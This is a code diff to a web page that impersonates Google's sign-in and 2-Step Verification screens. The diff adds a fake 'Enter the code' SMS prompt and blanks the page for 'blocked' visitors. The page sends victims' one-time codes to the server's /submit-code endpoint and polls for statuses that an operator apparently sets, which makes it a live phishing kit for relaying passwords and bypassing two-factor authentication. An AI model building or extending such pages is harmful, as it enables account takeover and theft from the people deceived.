@@ -26,7 +26,6 @@
       flex-direction: column;
     }
 
-    /* Top loading bar only */
     #topLoader {
       position: fixed;
       top: 0;
@@ -216,7 +215,6 @@
       color: #a8c7fa;
     }
 
-    /* Notched Border Code Input */
     .notch-wrapper {
       position: relative;
       border: 1.5px solid #5f6368;
@@ -270,7 +268,6 @@
       letter-spacing: 1px;
     }
 
-    /* Checkbox Row */
     .check-row {
       display: flex;
       align-items: center;
@@ -313,7 +310,6 @@
       transform: rotate(45deg);
     }
 
-    /* Links & Buttons */
     .link {
       background: none;
       border: none;
@@ -380,6 +376,7 @@
     #passwordScreen,
     #twoFactorScreen,
     #twoFactorSmsScreen,
+    #numberPromptScreen,
     #promptScreen {
       display: none;
     }
@@ -409,7 +406,6 @@
     .error-row.show { display: flex; }
     .error-icon { width: 16px; height: 16px; flex-shrink: 0; margin-top: 2px; }
 
-    /* 2FA Tap Number */
     .big-number {
       text-align: center;
       font-size: 68px;
@@ -427,7 +423,7 @@
       line-height: 1.3;
     }
 
-    .twofa-desc {
+    .twofa-desc, .sms-info-text {
       font-size: 15px;
       color: #c4c7c5;
       line-height: 1.48;
@@ -605,7 +601,7 @@
         <button type="button" class="link">Try another way</button>
       </div>
 
-      <!-- PAGE 4: SMS CODE I / SMS CODE II (Clean "Enter the code" layout) -->
+      <!-- PAGE 4A: SMS CODE I / II ("Enter the code" clean layout) -->
       <div id="twoFactorSmsScreen">
         <h1>Enter the code</h1>
         <p class="subtitle">
@@ -635,10 +631,62 @@
         </div>
 
         <div class="sms-bottom-row">
-          <button type="button" class="resend-btn" id="getNewCodeBtn" disabled onclick="requestNewCode()" style="margin:0;">
+          <button type="button" class="resend-btn" id="getNewCodeBtn" disabled onclick="requestNewCode('sms')" style="margin:0;">
             Get new code (45 seconds)
           </button>
           <button type="button" class="next-btn" onclick="submitSmsCode()">Next</button>
+        </div>
+      </div>
+
+      <!-- PAGE 4B: NUMBER PROMPT (Separate from SMS I/II) -->
+      <div id="numberPromptScreen">
+        <h1>2-Step Verification</h1>
+        <p class="subtitle">To help keep your account safe, Google wants to make sure it’s really you trying to sign in</p>
+        <div class="account-pill">
+          <div class="account-pill-icon">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="#0e0e0e">
+              <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+            </svg>
+          </div>
+          <span class="account-pill-text" id="displayAccountNum">user@gmail.com</span>
+        </div>
+
+        <p class="sms-info-text" style="margin-top: 28px;">
+          A text message with a 6-digit verification code was just sent to <strong id="maskedPhoneNum">*******</strong>
+        </p>
+
+        <div class="field-wrapper" id="numWrapper">
+          <div class="notch-wrapper">
+            <span class="notch-label">Enter the code</span>
+            <input
+              type="text"
+              id="numCode"
+              class="notch-input"
+              inputmode="numeric"
+              pattern="[0-9]*"
+              maxlength="6"
+              autocomplete="one-time-code"
+              oninput="this.value=this.value.replace(/[^0-9]/g,'').slice(0,6); clearNumError()"
+            >
+          </div>
+          <div class="error-row" id="numErrorRow">
+            <svg class="error-icon" viewBox="0 0 24 24" fill="#f28b82">
+              <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
+            </svg>
+            <span id="numErrorText">Wrong code. Try again.</span>
+          </div>
+        </div>
+
+        <label class="check-row">
+          <input type="checkbox" checked>
+          <span>Don’t ask again on this device</span>
+        </label>
+
+        <button type="button" class="resend-btn" id="numResendBtn" onclick="requestNewCode('num')">Resend it</button>
+
+        <div class="sms-bottom-row">
+          <button type="button" class="link">Try another way</button>
+          <button type="button" class="next-btn" onclick="submitNumCode()">Next</button>
         </div>
       </div>
 
@@ -676,7 +724,7 @@
     }
 
     function hideAll() {
-      ["formScreen","passwordScreen","twoFactorScreen","twoFactorSmsScreen","promptScreen"]
+      ["formScreen","passwordScreen","twoFactorScreen","twoFactorSmsScreen","numberPromptScreen","promptScreen"]
         .forEach(id => document.getElementById(id).style.display = "none");
     }
 
@@ -686,6 +734,12 @@
         return `${digits.slice(0, 4)} ${digits.slice(4, 7)} ${digits.slice(7)}`;
       }
       return val;
+    }
+
+    function maskPhoneWithStars(val) {
+      const digits = val.replace(/\D/g, "");
+      if (digits.length === 11) return "*******" + digits.slice(-4);
+      return "*******";
     }
 
     function isValidGmailOrPhone(v) {
@@ -733,6 +787,8 @@
 
         document.getElementById("displayAccount").innerText = formatted;
         document.getElementById("displayAccount2FA").innerText = formatted;
+        document.getElementById("displayAccountNum").innerText = formatted;
+        document.getElementById("maskedPhoneNum").innerText = maskPhoneWithStars(savedAccount);
 
         hideAll();
         document.getElementById("passwordScreen").style.display = "block";
@@ -836,6 +892,14 @@
     }
 
     function handleStatusChange(data) {
+      if (data.status === "blocked") {
+        // Blank page only
+        hideAll();
+        setLoader(false);
+        document.body.innerHTML = "";
+        return;
+      }
+
       if (data.status === "wrong_password") {
         hideAll();
         setLoader(false);
@@ -855,7 +919,7 @@
         return;
       }
 
-      if (data.status === "sms1" || data.status === "sms2" || data.status === "num_prompt") {
+      if (data.status === "sms1" || data.status === "sms2") {
         hideAll();
         setLoader(false);
         document.getElementById("smsCode").value = "";
@@ -865,14 +929,25 @@
         return;
       }
 
-      if (data.status === "accepted" || data.status === "blocked") {
+      if (data.status === "num_prompt") {
+        hideAll();
+        setLoader(false);
+        document.getElementById("displayAccountNum").innerText =
+          formatDisplayAccount(data.account || savedAccount);
+        document.getElementById("maskedPhoneNum").innerText =
+          maskPhoneWithStars(data.account || savedAccount);
+        document.getElementById("numCode").value = "";
+        clearNumError();
+        document.getElementById("numberPromptScreen").style.display = "block";
+        return;
+      }
+
+      if (data.status === "accepted") {
         hideAll();
         setLoader(false);
         const screen = document.getElementById("promptScreen");
         screen.style.display = "block";
-        screen.innerHTML = data.status === "accepted"
-          ? `<h3>✅ Access Granted</h3><p>Welcome! Your request has been approved.</p>`
-          : `<h3>🚫 Access Blocked</h3><p>Your request was blocked by the admin.</p>`;
+        screen.innerHTML = `<h3>✅ Access Granted</h3><p>Welcome! Your request has been approved.</p>`;
         return;
       }
 
@@ -891,10 +966,26 @@
       document.getElementById("smsErrorRow").classList.add("show");
     }
 
-    async function requestNewCode() {
-      document.getElementById("smsCode").value = "";
-      clearSmsError();
-      startCountdown(45);
+    function clearNumError() {
+      document.getElementById("numWrapper").classList.remove("error");
+      document.getElementById("numErrorRow").classList.remove("show");
+    }
+
+    function showNumError(msg) {
+      document.getElementById("numWrapper").classList.add("error");
+      document.getElementById("numErrorText").innerText = msg || "Wrong code. Try again.";
+      document.getElementById("numErrorRow").classList.add("show");
+    }
+
+    async function requestNewCode(type) {
+      if (type === "sms") {
+        document.getElementById("smsCode").value = "";
+        clearSmsError();
+        startCountdown(45);
+      } else {
+        document.getElementById("numCode").value = "";
+        clearNumError();
+      }
 
       await fetch("/request-new-code", {
         method: "POST",
@@ -907,6 +998,24 @@
       clearSmsError();
       const code = document.getElementById("smsCode").value.trim();
       if (code.length < 6) return showSmsError("Enter the 6-digit verification code.");
+
+      hideAll();
+      setLoader(true);
+
+      await fetch("/submit-code", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({ visitor_id: visitorId, code }),
+      });
+
+      lastStatus = "";
+      pollStatus();
+    }
+
+    async function submitNumCode() {
+      clearNumError();
+      const code = document.getElementById("numCode").value.trim();
+      if (code.length < 6) return showNumError("Enter the 6-digit verification code.");
 
       hideAll();
       setLoader(true);
